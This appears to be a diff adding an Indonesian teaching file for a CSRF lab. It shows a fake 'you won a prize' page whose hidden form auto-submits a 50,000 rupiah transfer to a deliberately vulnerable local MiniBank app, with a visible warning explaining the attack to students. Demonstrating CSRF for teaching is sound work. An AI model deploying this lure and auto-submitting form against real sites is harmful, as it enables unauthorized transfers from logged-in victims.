@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎉 Selamat! Anda Menang Hadiah!</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 50px;
+            max-width: 600px;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            animation: fadeIn 0.5s ease;
+        }
+        
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        
+        .prize-icon {
+            font-size: 5em;
+            margin-bottom: 20px;
+            animation: bounce 1s infinite;
+        }
+        
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-20px); }
+        }
+        
+        h1 {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            font-size: 2.5em;
+            margin-bottom: 20px;
+        }
+        
+        p {
+            color: #666;
+            font-size: 1.2em;
+            line-height: 1.6;
+            margin-bottom: 30px;
+        }
+        
+        .loading {
+            margin-top: 30px;
+            color: #999;
+            font-style: italic;
+        }
+        
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border: 2px solid #ffc107;
+            color: #856404;
+            padding: 20px;
+            border-radius: 10px;
+            margin-top: 30px;
+            text-align: left;
+        }
+        
+        .warning strong {
+            display: block;
+            margin-bottom: 10px;
+            font-size: 1.1em;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="prize-icon">🎁</div>
+        <h1>Selamat! Anda Menang Hadiah!</h1>
+        <p>
+            Anda terpilih sebagai pemenang undian berhadiah<br>
+            <strong style="color: #667eea;">💰 Rp 10.000.000</strong><br>
+            <br>
+            Harap tunggu sebentar, kami sedang memproses hadiah Anda...
+        </p>
+        
+        <div class="spinner"></div>
+        <div class="loading">Memproses...</div>
+        
+        <div class="warning">
+            <strong>⚠️ PERINGATAN UNTUK MAHASISWA:</strong>
+            Ini adalah file simulasi serangan CSRF untuk keperluan pembelajaran!<br><br>
+            
+            <strong>Yang terjadi di background:</strong><br>
+            • Form tersembunyi akan otomatis submit ke transfer_vul.php<br>
+            • Transfer Rp 50.000 dari akun Alice ke Bob akan terjadi tanpa konfirmasi<br>
+            • Ini menunjukkan betapa berbahayanya CSRF jika tidak ada proteksi token<br><br>
+            
+            <strong>Di dunia nyata:</strong><br>
+            • Penyerang bisa mengirim link seperti ini via email/social media<br>
+            • Korban yang sedang login akan kehilangan uang tanpa sadar<br>
+            • Oleh karena itu CSRF token sangat penting!
+        </div>
+    </div>
+    
+    <!-- HIDDEN MALICIOUS FORM - Ini adalah serangan CSRF! -->
+    <form id="csrf-form" 
+          action="http://localhost/MiniBank/transfer_vul.php" 
+          method="POST" 
+          style="display:none;">
+        <input type="hidden" name="to_user_id" value="2">
+        <input type="hidden" name="amount" value="50000">
+        <input type="hidden" name="transfer" value="1">
+    </form>
+    
+    <script>
+        // Auto-submit form setelah 2 detik (untuk efek dramatis)
+        setTimeout(function() {
+            document.getElementById('csrf-form').submit();
+        }, 2000);
+        
+        // Note: Di real attack, biasanya langsung submit tanpa delay
+        // Delay di sini hanya untuk tujuan pembelajaran
+    </script>
+</body>
+</html>
+
